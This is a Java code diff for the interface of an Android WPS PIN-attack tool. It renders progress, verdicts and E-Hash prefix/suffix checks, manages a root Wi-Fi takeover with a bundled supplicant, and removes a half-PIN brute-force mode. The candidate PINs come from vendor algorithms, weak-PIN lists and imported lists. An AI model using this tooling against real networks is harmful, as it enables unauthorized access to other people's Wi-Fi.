+        final boolean running = wpsTaskMgr().isActive();
+        String head;
+        String why;
+        int bg;
+        int edge;
+
+        if (running) {
+            int done = wpsSession == null ? 0 : wpsSession.tried;
+            int total = Math.max(wpsPlanCount, done);
+            head = L.s("正在尝试 " + done + " / " + total,
+                    "running " + done + " / " + total);
+            long el = wpsSession == null ? 0 : wpsSession.totalMs;
+            String eta = L.s("已用 ", "elapsed ") + io.github.wlmosv_png.wpaforge.wps
+                    .WpsEngine.human(el);
+            if (wpsPlanCount > done && done > 0 && el > 0) {
+                long per = el / done;
+                eta += L.s(" · 剩余约 ", " · eta ")
+                        + io.github.wlmosv_png.wpaforge.wps.WpsEngine
+                        .human(per * (wpsPlanCount - done));
+            }
+            why = eta;
+            bg = AmberTheme.ACCENT_BG;
+            edge = AmberTheme.ACCENT_EDGE;
+        } else if (wpsSession != null
+                && !io.github.wlmosv_png.wpaforge.wps.WpsEngine.V_RUNNING
+                        .equals(wpsSession.verdict)) {
+            /* 已经跑过一轮并且有终局判定：结论带必须给**结论**，
+             * 而不是继续挂着开跑前的「可以打 · 65 次」——
+             * 那会让人以为任务还在等开始（自测时就是这样误读的）。 */
+            head = io.github.wlmosv_png.wpaforge.wps.WpsEngine.verdictText(
+                    wpsSession.verdict, zh);
+            why = L.s("按「重新开始」可以再试一次；换目标也可以。",
+                    "Press Restart to try again, or pick another target.");
+            boolean hit = io.github.wlmosv_png.wpaforge.wps.WpsEngine.V_HIT
+                    .equals(wpsSession.verdict);
+            boolean dead = io.github.wlmosv_png.wpaforge.wps.WpsEngine.V_NO_PIN
+                    .equals(wpsSession.verdict)
+                    || io.github.wlmosv_png.wpaforge.wps.WpsEngine.V_LOCKED
+                    .equals(wpsSession.verdict)
+                    || io.github.wlmosv_png.wpaforge.wps.WpsEngine.V_AP_LOCKED
+                    .equals(wpsSession.verdict);
+            bg = hit ? AmberTheme.OK_BG : (dead ? AmberTheme.DANGER_SOFT_BG
+                    : AmberTheme.WARN_BG);
+            edge = dead ? AmberTheme.EDGE_DANGER : AmberTheme.EDGE;
+            wpsVerdictLine.setText(head);
+            wpsVerdictLine.setTextColor(hit ? OK_GREEN : (dead ? DANGER : AmberTheme.WARN));
+            wpsVerdictWhy.setText(why);
+            wpsVerdictCard.setBackground(roundBgStroked(
+                    bg, edge, AmberTheme.RADIUS_CARD, 0.9f));
+            return;
+        } else if (t == null) {
+            head = L.s("先选一个目标", "Pick a target first");
+            why = L.s("点「扫描」找附近的 WPS 网络，再点「选择」挑一个。",
+                    "Tap Scan for nearby WPS networks, then Pick one.");
+            bg = AmberTheme.CARD_2;
+            edge = AmberTheme.EDGE;
+        } else if (plan != null && !plan.runnable) {
+            head = L.s("这个目标打不了", "Cannot attack this target");
+            why = plan.headline(zh);
+            bg = AmberTheme.DANGER_SOFT_BG;
+            edge = AmberTheme.EDGE_DANGER;
+        } else {
+            head = L.s("可以打 · " + (plan == null ? 0 : plan.totalCount) + " 次",
+                    "Attackable · " + (plan == null ? 0 : plan.totalCount) + " tries");
+            String a = io.github.wlmosv_png.wpaforge.wps.WpsPlan.humanDuration(
+                    plan == null ? 0 : plan.fastSeconds(), zh);
+            String b = io.github.wlmosv_png.wpaforge.wps.WpsPlan.humanDuration(
+                    plan == null ? 0 : plan.slowSeconds(), zh);
+            why = L.s(a + " ~ " + b + " · 按下面的顺序自动试，命中就停",
+                    a + " ~ " + b + " · runs the steps below, stops on a hit");
+            bg = AmberTheme.OK_BG;
+            edge = AmberTheme.EDGE;
+        }
+
+        wpsVerdictLine.setText(head);
+        wpsVerdictLine.setTextColor(running ? ACCENT
+                : (t != null && plan != null && !plan.runnable) ? DANGER : TEXT);
+        wpsVerdictWhy.setText(why);
+        wpsVerdictCard.setBackground(roundBgStroked(
+                bg, edge, AmberTheme.RADIUS_CARD, 0.9f));
+    }
+
+    /**
+     * 引擎状态压成一行（1.9.106）。
+     *
+     * <p>接管模式是**必需**的：系统 supplicant 把 WPS_CANCEL / DISCONNECT / SCAN
+     * 全裁掉了，logcat 里 0 条 WPS 协议日志 —— 不接管就永远看不到协议事实。
+     * 所以它不该是一个要用户理解的开关，而是「开始时会自动做、并提前说清会断网」。
+     *
+     * <p>只有两种情况下出现按钮：上次没恢复完（残留标记）、上次失败。
+     */
+    private void renderWpsEngineLine() {
+        if (wpsEngineLine == null) return;
+        final boolean zh = zhUi();
+        final io.github.wlmosv_png.wpaforge.wps.WpsNative.State st =
+                io.github.wlmosv_png.wpaforge.wps.WpsNative.state();
+        String s;
+        int color;
+        boolean needRestore = false;
+
+        if (st.phase == io.github.wlmosv_png.wpaforge.wps.WpsNative.Phase.ACTIVE) {
+            s = L.s("接管中 · 本机已断网，结束后自动恢复", "takeover active - offline until it ends");
+            color = ACCENT;
+        } else if (st.phase == io.github.wlmosv_png.wpaforge.wps.WpsNative.Phase.PREPARING) {
+            s = L.s("准备中（正在暂停系统 Wi-Fi）", "preparing (pausing system Wi-Fi)");
+            color = AmberTheme.WARN;
+        } else if (st.phase == io.github.wlmosv_png.wpaforge.wps.WpsNative.Phase.RESTORING) {
+            s = L.s("正在恢复网络…", "restoring network…");
+            color = AmberTheme.WARN;
+        } else if (st.phase == io.github.wlmosv_png.wpaforge.wps.WpsNative.Phase.FAILED) {
+            s = L.s("上次接管失败：" + (st.lastError == null || st.lastError.isEmpty()
+                    ? "原因未知" : st.lastError), "last takeover failed: " + st.lastError);
+            color = DANGER;
+            needRestore = true;
+        } else if (io.github.wlmosv_png.wpaforge.wps.WpsNative.hasPendingRestore(this)) {
+            s = L.s("检测到上次没恢复完 —— 点下面「恢复网络」",
+                    "previous run did not restore - tap Restore network");
+            color = DANGER;
+            needRestore = true;
+        } else if (!io.github.wlmosv_png.wpaforge.wps.WpsNative.abiSupported()
+                || !io.github.wlmosv_png.wpaforge.wps.WpsBundled.ready(this)) {
+            s = L.s("引擎受限：自带 supplicant 不可用（需 arm64 + 资源就绪）——"
+                            + "只能用系统 supplicant，而它的 WPS 命令被裁剪，基本跑不通",
+                    "bundled engine unavailable (needs arm64 + assets) - the system "
+                            + "supplicant has its WPS commands trimmed, so this will not work");
+            color = DANGER;
+        } else {
+            s = L.s("引擎：自带 supplicant（开始时会接管 Wi-Fi 约几十秒，结束自动恢复）",
+                    "engine: bundled supplicant (takes over Wi-Fi during the run, "
+                            + "restored afterwards)");
+            color = AmberTheme.TEXT_FAINT;
+        }
+        wpsEngineLine.setText(s);
+        wpsEngineLine.setTextColor(color);
+        if (wpsTakeoverRestoreBtn != null) {
+            wpsTakeoverRestoreBtn.setVisibility(needRestore ? View.VISIBLE : View.GONE);
+        }
+    }
+
+    /**
+     * 渲染协议卡（1.9.106 接线）。
+     *
+     * <p>这是「能不能打」最硬的证据，比任何文案都可信：
+     * M2D 是否收到、E-Hash1/2 校验结果、EAP 是否失败。
+     */
+    private void renderWpsProtoCard(String verdict, int hash1, int hash2,
+                                    boolean sawM2d, boolean sawAfter) {
+        if (wpsProtoView == null) return;
+        final boolean zh = zhUi();
+
+        StringBuilder sb = new StringBuilder();
+        sb.append(two(zh ? "M2D" : "M2D",
+                sawM2d ? (zh ? "收到" : "got") : (zh ? "未收到" : "none")));
+        sb.append('\n').append(two(zh ? "M3+" : "M3+",
+                sawAfter ? (zh ? "进入正式交换" : "exchange") : (zh ? "未进入" : "none")));
+        if (hash1 != 0) {
+            sb.append('\n').append(two("E-Hash1", hash1 > 0
+                    ? (zh ? "通过 → 前 4 位正确" : "match (prefix OK)")
+                    : (zh ? "不匹配 → 前 4 位错误" : "mismatch (prefix wrong)")));
+        }
+        if (hash2 != 0) {
+            sb.append('\n').append(two("E-Hash2", hash2 > 0
+                    ? (zh ? "通过 → 后 3 位正确" : "match (suffix OK)")
+                    : (zh ? "不匹配 → 后 3 位错误" : "mismatch (suffix wrong)")));
+        }
+        if (verdict != null && !verdict.isEmpty()) {
+            String text;
+            try {
+                text = io.github.wlmosv_png.wpaforge.wps.WpsProtoLog.verdictText(
+                        io.github.wlmosv_png.wpaforge.wps.WpsProtoLog.Verdict
+                                .valueOf(verdict), zh);
+            } catch (Throwable t) {
+                text = verdict;
+            }
+            sb.append('\n').append(two(zh ? "结论" : "verdict", text));
+        }
+        if (sb.length() == 0) {
+            sb.append(L.s("等待任务…（接管模式下这里会显示真实协议交互）",
+                    "waiting… (real protocol exchange shows up here)"));
+        }
+        wpsProtoView.setText(sb.toString());
+
+        if (wpsProtoBadge != null) {
+            boolean ok = "PREFIX_OK".equals(verdict) || "SUCCESS".equals(verdict)
+                    || "PIN_OK".equals(verdict);
+            boolean bad = "ABORT_AFTER_M2D".equals(verdict) || "AP_LOCKED".equals(verdict)
+                    || "PREFIX_WRONG".equals(verdict) || "NO_M2D".equals(verdict);
+            wpsProtoBadge.setText(ok ? L.s("有进展", "progress")
+                    : bad ? L.s("有结论", "concluded")
+                          : L.s("进行中", "running"));
+            wpsProtoBadge.setTextColor(ok ? OK_GREEN : bad ? AmberTheme.WARN
+                    : AmberTheme.TEXT_DIM);
+        }
+    }
+
+    /** 等宽两列：{@code 左标签  右值}。 */
+    private static String two(String k, String v) {
+        StringBuilder sb = new StringBuilder(k);
+        while (sb.length() < 10) sb.append(' ');
+        return sb.append(v).toString();
+    }
+
+    /** 日志筛选：切换最低级别（全部 \/ 关键 \/ 问题）。 */
+    private void setWpsLogLevel(io.github.wlmosv_png.wpaforge.wps.WpsLogManager.Level lv) {
+        wpsLogMin = lv;
+        styleWpsLogFilter();
+        refreshWpsLogView();
+    }
+
+    /** 日志筛选胶囊的选中态（三档互斥）。 */
+    private void styleWpsLogFilter() {
+        styleWpsChip(wpsLogChipKey,
+                wpsLogMin == io.github.wlmosv_png.wpaforge.wps.WpsLogManager.Level.INFO);
+        styleWpsChip(wpsLogChipIssue,
+                wpsLogMin == io.github.wlmosv_png.wpaforge.wps.WpsLogManager.Level.WARN);
+        styleWpsChip(wpsLogChipAll,
+                wpsLogMin == io.github.wlmosv_png.wpaforge.wps.WpsLogManager.Level.DEBUG);
+    }
+
+    private void styleWpsChip(TextView t, boolean on) {
+        if (t == null) return;
+        t.setTextColor(on ? ACCENT : AmberTheme.TEXT_DIM);
+        t.setBackground(roundBg(on ? AmberTheme.ACCENT_BG : AmberTheme.CARD_2,
+                AmberTheme.RADIUS_CHIP));
+    }
+
+    /** 折叠 / 展开日志。 */
+    private void toggleWpsLog() {
+        wpsLogOpen = !wpsLogOpen;
+        if (wpsLogCard != null) {
+            wpsLogCard.setVisibility(wpsLogOpen ? View.VISIBLE : View.GONE);
+        }
+        if (wpsLogScroll != null) {
+            wpsLogScroll.setVisibility(wpsLogOpen ? View.VISIBLE : View.GONE);
+        }
+        if (wpsLogChevron != null) {
+            wpsLogChevron.setImageDrawable(new io.github.wlmosv_png.wpaforge.ui.StatusIcons(
+                    wpsLogOpen ? io.github.wlmosv_png.wpaforge.ui.StatusIcons.Kind.CHEVRON_DOWN
+                               : io.github.wlmosv_png.wpaforge.ui.StatusIcons.Kind.CHEVRON_RIGHT,
+                    ACCENT));
+        }
+        if (wpsLogOpen) refreshWpsLogView();
+    }
+
+    /** 级别 → 颜色（日志正文按级别上色）。 */
+    private static int wpsLogColor(io.github.wlmosv_png.wpaforge.wps.WpsLogManager.Level lv) {
+        switch (lv) {
+            case DEBUG:
+                return AmberTheme.TERM_DIM;
+            case OK:
+                return OK_GREEN;
+            case WARN:
+                return AmberTheme.WARN;
+            case ERR:
+                return AmberTheme.DANGER;
+            case INFO:
+            default:
+                return AmberTheme.TERM_FG;
+        }
+    }
+
+    /**
+     * 刷新日志视图（1.9.106：按**级别**筛选与上色）。
+     *
+     * <p>旧版按行内容做子串匹配（{@code line.contains("[结论]")}）来「猜」重要性 ——
+     * 改一句提示语筛选就静默失效，且没有任何测试会发现。
+     * 现在级别是条目上的字段（{@code WpsLogManager.Level}），
+     * 筛选与颜色都读它，与文案无关。
+     */
+    private void refreshWpsLogView() {
+        if (wpsLogView == null) return;
+        java.util.List<io.github.wlmosv_png.wpaforge.wps.WpsLogManager.Entry> list =
+                wpsLogMgr.entries(wpsLogMin);
+        android.text.SpannableStringBuilder sb = new android.text.SpannableStringBuilder();
+        for (io.github.wlmosv_png.wpaforge.wps.WpsLogManager.Entry e : list) {
+            int start = sb.length();
+            sb.append(e.line());
+            sb.setSpan(new android.text.style.ForegroundColorSpan(wpsLogColor(e.level)),
+                    start, sb.length(), android.text.Spanned.SPAN_EXCLUSIVE_EXCLUSIVE);
+            sb.append('\n');
+        }
+        if (sb.length() == 0) {
+            sb.append(L.s("[*] 这一档暂时没有日志\n", "[*] nothing at this level yet\n"));
+        }
+        wpsLogView.setText(sb);
+        if (wpsLogCount != null) {
+            int all = wpsLogMgr.count(io.github.wlmosv_png.wpaforge.wps.WpsLogManager.Level.DEBUG);
+            int issues = wpsLogMgr.count(io.github.wlmosv_png.wpaforge.wps.WpsLogManager.Level.WARN);
+            wpsLogCount.setText(wpsLogMin == io.github.wlmosv_png.wpaforge.wps.WpsLogManager.Level.DEBUG
+                    ? String.valueOf(all)
+                    : list.size() + "/" + all
+                      + (issues > 0 ? " · " + L.s("问题 " + issues, "issues " + issues) : ""));
+            wpsLogCount.setTextColor(issues > 0 ? AmberTheme.WARN : AmberTheme.TEXT_FAINT);
+        }
+        if (wpsLogScroll != null && wpsLogOpen) {
+            wpsLogScroll.post(() -> wpsLogScroll.fullScroll(View.FOCUS_DOWN));
+        }
     }
 
     /**
@@ -2313,153 +2871,6 @@ public class MainActivity extends Activity {
      * 「附近没有 WPS 网络」，而实际是「还没开始找」。
      * 这两种状态在用户眼里完全不同（前者是结论，后者是未开始）。
      */
-
-    /**
-     * 渲染「接管模式」卡（1.9.103）。
-     *
-     * <p>状态来源只有两处：用户偏好（{@code wpsTakeoverEnabled}）与
-     * {@link io.github.wlmosv_png.wpaforge.wps.WpsNative#state()}。
-     * 不另造状态，避免界面与执行链各说一套。
-     */
-    private void renderWpsTakeoverCard() {
-        if (wpsTakeoverCard == null) return;
-        final boolean zh = L.s("a", "b").equals("a");
-        final io.github.wlmosv_png.wpaforge.wps.WpsNative.State st =
-                io.github.wlmosv_png.wpaforge.wps.WpsNative.state();
-
-        // 可用性：root + arm64 + 资产。不可用时把原因说清，不装作能用。
-        final boolean abiOk = io.github.wlmosv_png.wpaforge.wps.WpsNative.abiSupported();
-        final boolean assetOk = io.github.wlmosv_png.wpaforge.wps.WpsBundled.ready(this);
-        final boolean usable = abiOk && assetOk;
-
-        String status;
-        int color;
-        if (st.phase == io.github.wlmosv_png.wpaforge.wps.WpsNative.Phase.ACTIVE) {
-            status = L.s("接管中 · 本机已断开网络（结束后会自动恢复）",
-                    "ACTIVE - this device is offline until the run finishes");
-            color = ACCENT;
-        } else if (st.phase == io.github.wlmosv_png.wpaforge.wps.WpsNative.Phase.PREPARING) {
-            status = L.s("准备中…（正在暂停系统 Wi-Fi）", "preparing… (pausing system Wi-Fi)");
-            color = AmberTheme.WARN;
-        } else if (st.phase == io.github.wlmosv_png.wpaforge.wps.WpsNative.Phase.RESTORING) {
-            status = L.s("正在恢复网络…", "restoring network…");
-            color = AmberTheme.WARN;
-        } else if (st.phase == io.github.wlmosv_png.wpaforge.wps.WpsNative.Phase.FAILED) {
-            String why = st.lastError == null || st.lastError.isEmpty()
-                    ? L.s("未知原因", "unknown") : st.lastError;
-            status = L.s("上次接管失败：" + why, "last takeover failed: " + why);
-            color = AmberTheme.DANGER;
-        } else if (io.github.wlmosv_png.wpaforge.wps.WpsNative.hasPendingRestore(this)) {
-            status = L.s("检测到上次没恢复完 — 点「恢复网络」",
-                    "previous run did not restore - tap \"Restore network\"");
-            color = AmberTheme.DANGER;
-        } else if (wpsTakeoverEnabled) {
-            status = usable
-                    ? L.s("已启用 · 开始攻击时会接管 Wi-Fi（期间断网）",
-                          "enabled - Wi-Fi will be taken over when a run starts")
-                    : L.s("已启用，但本机条件不足", "enabled, but this device lacks the prerequisites");
-            color = usable ? OK_GREEN : AmberTheme.DANGER;
-        } else {
-            status = L.s("未启用 —— 用系统 supplicant（本机 WPS 命令被裁剪，基本不可用）",
-                    "disabled - using the system supplicant (WPS commands are OEM-trimmed here)");
-            color = AmberTheme.TEXT_DIM;
-        }
-        if (wpsTakeoverStatus != null) {
-            wpsTakeoverStatus.setText(status);
-            wpsTakeoverStatus.setTextColor(color);
-        }
-
-        // 事实说明：本机到底缺什么（可验证的事实，不是猜测）
-        StringBuilder why = new StringBuilder();
-        why.append(L.s("本机 supplicant 实测：", "measured on this device: "));
-        why.append(L.s("WPS_CANCEL / DISCONNECT / SCAN 均回 UNKNOWN COMMAND；logcat 无 WPS 协议日志。",
-                "WPS_CANCEL / DISCONNECT / SCAN all return UNKNOWN COMMAND; "
-                        + "logcat has no WPS protocol logs."));
-        why.append("\n");
-        why.append(L.s("接管后：自带 wpa_supplicant v2.10 + 完整协议日志（可判 E-Hash 前缀）。",
-                "after takeover: bundled wpa_supplicant v2.10 + full protocol log "
-                        + "(E-Hash prefix verification works)."));
-        if (!abiOk) {
-            why.append("\n").append(L.s("✗ 本机不是 arm64", "✗ not arm64"));
-        }
-        if (!assetOk) {
-            long mb = io.github.wlmosv_png.wpaforge.wps.WpsBundled.sizeOnDisk(this) / (1024 * 1024);
-            why.append("\n").append(abiOk
-                    ? L.s("· 组件尚未解压（首次启用时解压，约 17MB；当前 " + mb + "MB）",
-                          "· components not extracted yet (about 17MB on first enable; now "
-                                  + mb + "MB)")
-                    : "");
-        }
-        if (wpsTakeoverWhy != null) wpsTakeoverWhy.setText(why.toString());
-
-        if (wpsTakeoverBtn != null) {
-            wpsTakeoverBtn.setText(wpsTakeoverEnabled
-                    ? L.s("停用接管", "Disable takeover")
-                    : L.s("启用接管", "Enable takeover"));
-            /* 1.9.103 修正（真机踩到）：不能用 usable 当判据。
-             *
-             * usable 包含「资产已解压」，而解压是**点启用之后**才做的 ——
-             * 用 usable 控按钮会形成死锁：解压要启用、启用要已解压。
-             * 只要 arm64 就能点；root 在真正开始时才检查（并明确报错）。 */
-            wpsTakeoverBtn.setEnabled(abiOk || wpsTakeoverEnabled);
-        }
-        if (wpsTakeoverRestoreBtn != null) {
-            /* 恢复网络是**逃生舱**：任何时候都能点。
-             * 它幂等且只做「开 Wi-Fi + 杀残留」，没有副作用。 */
-            wpsTakeoverRestoreBtn.setEnabled(true);
-        }
-    }
-
-    /** 启用 / 停用接管模式（1.9.103）。 */
-    private void onToggleTakeover() {
-        if (wpsTaskMgr().isRunning()) {
-            Toast.makeText(this, L.s("任务运行中，先停止再改接管设置",
-                    "Stop the running task before changing takeover"), Toast.LENGTH_SHORT).show();
-            return;
-        }
-        if (wpsTakeoverEnabled) {
-            wpsTakeoverEnabled = false;
-            Prefs.setWpsTakeover(this, false);
-            renderWpsTakeoverCard();
-            return;
-        }
-        // 启用前把代价说清（断网 + 约 17MB）。用户点过才真正打开。
-        io.github.wlmosv_png.wpaforge.ui.NetDialog d =
-                new io.github.wlmosv_png.wpaforge.ui.NetDialog(this,
-                        L.s("启用接管模式？", "Enable takeover mode?"),
-                        L.s("接管模式会让本应用独占 Wi-Fi 网卡：\n\n"
-                                        + "· 运行期间手机没有网络（约十几秒到数分钟）\n"
-                                        + "· 结束后自动恢复 Wi-Fi 开关并重连\n"
-                                        + "· 首次启用会解压组件（约 17MB，仅一次）\n"
-                                        + "· 需要 root 与 arm64 设备\n\n"
-                                        + "为什么必须这样：本机系统 supplicant 被厂商裁剪，"
-                                        + "WPS 命令与协议日志都不存在 —— 不接管就没法做 WPS。",
-                                "Takeover mode makes this app exclusively own the Wi-Fi card:\n\n"
-                                        + "· No network during the run (seconds to minutes)\n"
-                                        + "· Wi-Fi is re-enabled automatically afterwards\n"
-                                        + "· First enable extracts ~17MB of components (once)\n"
-                                        + "· Requires root and an arm64 device\n\n"
-                                        + "Why: the system supplicant on this device is OEM-trimmed; "
-                                        + "WPS commands and protocol logs simply do not exist."));
-        d.setNegative(L.s("取消", "Cancel"), null);
-        d.setPositive(L.s("启用", "Enable"), dd -> {
-            wpsTakeoverEnabled = true;
-            Prefs.setWpsTakeover(this, true);
-            renderWpsTakeoverCard();
-            // 组件解压放后台（17MB 不能在主线程做）
-            new Thread(() -> {
-                final boolean ok = io.github.wlmosv_png.wpaforge.wps.WpsBundled.ensure(
-                        getApplicationContext());
-                runOnUiThread(() -> {
-                    wpsLog(ok ? L.s("[接管] 组件就绪", "[takeover] components ready")
-                              : L.s("[接管] 组件解压失败（磁盘空间？）",
-                                    "[takeover] extraction failed (disk space?)"));
-                    renderWpsTakeoverCard();
-                });
-            }, "wps-extract").start();
-        });
-        d.show();
-    }
 
     /**
      * 兜底：强制恢复网络（1.9.103）。
@@ -2482,7 +2893,7 @@ public class MainActivity extends Activity {
                                       "restore incomplete - tap again or check the Wi-Fi switch")
                                 : L.s("已恢复网络", "network restored"),
                         Toast.LENGTH_LONG).show();
-                renderWpsTakeoverCard();
+                renderWpsEngineLine();
                 runWpsEnvCheck();
             });
         }, "wps-restore").start();
@@ -2491,8 +2902,8 @@ public class MainActivity extends Activity {
     private void showWpsNotScanned() {
         if (wpsScanStatus != null) {
             wpsScanStatus.setText(L.s(
-                    "尚未扫描。点上方「扫描 AP」开始查找附近的 WPS 网络。",
-                    "Not scanned yet. Tap \"Scan APs\" above to look for nearby WPS networks."));
+                    "尚未扫描。点右上角「扫描」查找附近的 WPS 网络。",
+                    "Not scanned yet. Tap Scan at the top right to look for nearby WPS networks."));
             wpsScanStatus.setVisibility(View.VISIBLE);
         }
         if (wpsScanBar != null) wpsScanBar.setVisibility(View.GONE);
@@ -2579,18 +2990,13 @@ public class MainActivity extends Activity {
             }
         }, "wps-env-check").start();
     }
-    // 2026-11-08：完整枚举已从生产移除（10^7 不可行 + 内存打满）。旧 mode=4 回退拆半。
+    /* 1.9.106：这里只剩「候选从哪来」的三档。
+     * 拆半（原第 4 档）已从产品移除 —— 本机读不到前后两轮可比的协议日志，
+     * 且上万次尝试 × 8~30 秒 = 一天以上，现实中不可用。 */
     private static final String[] WPS_MODE_ZH = {
-            "厂商算法（BSSID 派生）", "内置弱 PIN 表", "我的列表（导入）",
-            "拆半攻击（先前 4 位、再后 3 位）"};
+            "厂商算法（BSSID 派生）", "内置弱 PIN 表", "我的列表（导入）"};
     private static final String[] WPS_MODE_EN = {
-            "Vendor algorithms", "Built-in weak PINs", "My list (imported)",
-            "Half-PIN attack (prefix then suffix)"};
-
-    /** 拆半：阶段 1 的断点（跨阶段切换保留） */
-    private int wpsHalfCursor1 = 0;
-    /** 拆半断点绑定的目标，防止换目标后接着别人的进度跑 */
-    private String wpsHalfBssid = "";
+            "Vendor algorithms", "Built-in weak PINs", "My list (imported)"};
 
     /* ---- 接管模式（1.9.103）---- */
     /** 用户是否启用了接管模式（持久化，见 Prefs）。 */
@@ -2599,54 +3005,6 @@ public class MainActivity extends Activity {
     private volatile boolean wpsTakeoverUsed = false;
     /** early-fail 的原因（WpsProtoLog.Verdict 名；空 = 没有）。 */
     private volatile String wpsProtoAbort = "";
-
-    /**
-     * 拆半要跑几十小时，必须能跨 App 重启续跑。
-     *
-     * <p>断点存成 **schema 化的单条记录**（io.github.wlmosv_png.wpaforge.wps.WpsCheckpoint）：
-     * 目标 BSSID + SSID + 策略 + 阶段 + 游标 + 前缀一起存。
-     * 旧版只存 BSSID 与游标 —— 换目标后照样显示「继续」、点下去却从头跑，
-     * 而且没有版本号、没有备份（第二阶段审计 P0-4）。
-     */
-    private void saveHalfState() {
-        try {
-            io.github.wlmosv_png.wpaforge.wps.WpsCheckpoint cp = new io.github.wlmosv_png.wpaforge.wps.WpsCheckpoint();
-            cp.taskId = wpsTaskId;
-            cp.bssid = wpsHalfBssid;
-            cp.ssid = wpsHalfSsid;
-            cp.mode = wpsMode;
-            cp.phase = wpsSession.halfPhase;
-            cp.cursor = wpsSession.halfCursor;
-            cp.cursor1 = wpsHalfCursor1;
-            cp.prefix = wpsSession.halfPrefix;
-            cp.updatedAtMs = System.currentTimeMillis();
-            if (!wpsTaskMgr().saveCheckpoint(cp)) {
-                wpsLog(L.s("[!] 断点写入失败 —— 本批进度没落盘（下次会从更早的位置重跑）",
-                        "[!] checkpoint write failed - progress not saved"));
-            }
-        } catch (Throwable t) {
-            wpsLog("[err] 断点写入: " + t);
-        }
-    }
-
-    /**
-     * 把断点装回内存。
-     *
-     * @return 空串 = 成功；否则是**给用户看的原因**（不再静默从头开始）
-     */
-    private String loadHalfState() {
-        io.github.wlmosv_png.wpaforge.wps.WpsCheckpoint.Parse p = wpsTaskMgr().loadFor(
-                wpsHalfBssid, wpsHalfSsid, wpsMode);
-        if (!p.ok()) return p.error == null ? "断点不可用" : p.error;
-        io.github.wlmosv_png.wpaforge.wps.WpsCheckpoint cp = p.cp;
-        wpsSession.halfPhase = cp.phase;
-        wpsSession.halfCursor = cp.cursor;
-        wpsHalfCursor1 = cp.cursor1;
-        wpsSession.halfPrefix = cp.prefix;
-        if (cp.taskId != null && !cp.taskId.isEmpty()) wpsTaskId = cp.taskId;
-        if (p.note != null && !p.note.isEmpty()) wpsLog("[i] " + p.note);
-        return "";
-    }
 
     // ---------------- 第二阶段：台账 ----------------
 
@@ -2662,7 +3020,9 @@ public class MainActivity extends Activity {
                         + "  BSSID=" + bssid,
                 "[target] SSID=" + (ssid == null || ssid.isEmpty() ? "(unknown)" : ssid)
                         + "  BSSID=" + bssid));
-        wpsLog(L.s("[策略] " + wpsModeLabel(mode), "[strategy] " + wpsModeLabel(mode)));
+        /* 1.9.106：执行已改为「按计划走」，wpsMode 不再决定跑什么，
+         * 所以这里不再打「策略=厂商算法」这种会误导人的一行 ——
+         * 真正要跑什么由紧随其后的 [计划] 日志说明。 */
         // 绑定到任务管理器（断点归属校验用；换目标后不会串进度）
         wpsTaskMgr().bind(wpsTaskId, bssid, ssid, mode, now);
         if (!wpsLedger().upsert(wpsTask)) {
@@ -2675,8 +3035,7 @@ public class MainActivity extends Activity {
         if (wpsTask == null) return;
         try {
             wpsTask.updatedAtMs = System.currentTimeMillis();
-            wpsTask.phase = wpsSession == null ? wpsTask.phase : wpsSession.halfPhase;
-            wpsTask.doneCount = wpsSession == null ? wpsTask.doneCount : wpsSession.halfCursor;
+            wpsTask.doneCount = wpsSession == null ? wpsTask.doneCount : wpsSession.tried;
             if (lastPin != null && !lastPin.isEmpty()) wpsTask.lastPin = lastPin;
             if (lastResult != null && !lastResult.isEmpty()) wpsTask.lastResult = lastResult;
             wpsLedger().upsert(wpsTask);
@@ -2694,8 +3053,7 @@ public class MainActivity extends Activity {
             wpsTask.endedAtMs = System.currentTimeMillis();
             wpsTask.updatedAtMs = wpsTask.endedAtMs;
             if (wpsSession != null) {
-                wpsTask.phase = wpsSession.halfPhase;
-                wpsTask.doneCount = wpsSession.halfCursor;
+                wpsTask.doneCount = wpsSession.tried;
                 if (wpsSession.hitPin != null && !wpsSession.hitPin.isEmpty()) {
                     wpsTask.hitPin = wpsSession.hitPin;
                     wpsTask.hitVerdict = wpsSession.hitVerdict;
@@ -2881,168 +3239,11 @@ public class MainActivity extends Activity {
         }, "wps-import").start();
     }
 
-    private String wpsStrategyName() {
-        return L.s(WPS_MODE_ZH[wpsMode], WPS_MODE_EN[wpsMode]);
-    }
-
-    /** 某档策略的真实前置条件（候选数与可用性都来自实际数据）。 */
-    private io.github.wlmosv_png.wpaforge.wps.WpsStrategyManager.Readiness
-            wpsStrategyReadiness(int mode) {
-        int cand = 0;
-        try {
-            if (mode == 3) {
-                cand = 0;   // 拆半不依赖候选列表
-            } else if (wpsTargetMgr.selected() != null) {
-                cand = io.github.wlmosv_png.wpaforge.wps.WpsStrategyManager
-                        .candidates(mode, wpsTargetMgr.selected().bssid, getFilesDir()).size();
-            }
-        } catch (Throwable ignored) {
-        }
-        /* 1.9.102：拆半的可用性必须带上「本机能否读到 WPS 协议消息」这一实测事实，
-         * 以及真实的单次窗口（WPS_PER_TRY_SEC），否则页面会承诺做不到的效果。 */
-        return io.github.wlmosv_png.wpaforge.wps.WpsStrategyManager
-                .readiness(mode, cand, wpsTargetMgr.selected() != null,
-                        io.github.wlmosv_png.wpaforge.wps.WpsController.lastEvReadability(),
-                        WPS_PER_TRY_SEC);
-    }
-
-    private void refreshWpsStrategy() {
-        renderWpsModeList();
-    }
-
-    /** 策略列表：一行一档，点哪档用哪档（原来是单按钮循环切，容易点错也不知道共几档）。 */
-    private void renderWpsModeList() {
-        if (wpsModeList == null) return;
-        wpsModeList.removeAllViews();
-        final boolean zh = L.s("a", "b").equals("a");
-        for (int i = 0; i < WPS_MODE_ZH.length; i++) {
-            final int mode = i;
-            final boolean on = (wpsMode == i);
-            // 紧凑单选行：第一行 = 单选标记 + 策略名 + 状态；第二行 = 一句说明。
-            // 整个策略区由多个 64–84dp 的行组成，不再是大框套小框。
-            LinearLayout row = new LinearLayout(this);
-            row.setOrientation(LinearLayout.VERTICAL);
-            row.setBackground(roundBgStroked(on ? AmberTheme.ACCENT_BG : SURFACE,
-                    on ? ACCENT : BTN_2ND_EDGE, 16, 0.8f));
-            row.setPadding(px(14), px(10), px(14), px(10));
-            LinearLayout.LayoutParams rlp = new LinearLayout.LayoutParams(
-                    ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT);
-            rlp.bottomMargin = px(6);
-            row.setLayoutParams(rlp);
-            row.setClickable(true);
-
-            // 第一行：单选标记 + 名称 + 状态胶囊（右）
-            LinearLayout t1 = new LinearLayout(this);
-            t1.setOrientation(LinearLayout.HORIZONTAL);
-            t1.setGravity(android.view.Gravity.CENTER_VERTICAL);
-            TextView dot = new TextView(this);
-            dot.setText(on ? "● " : "○ ");
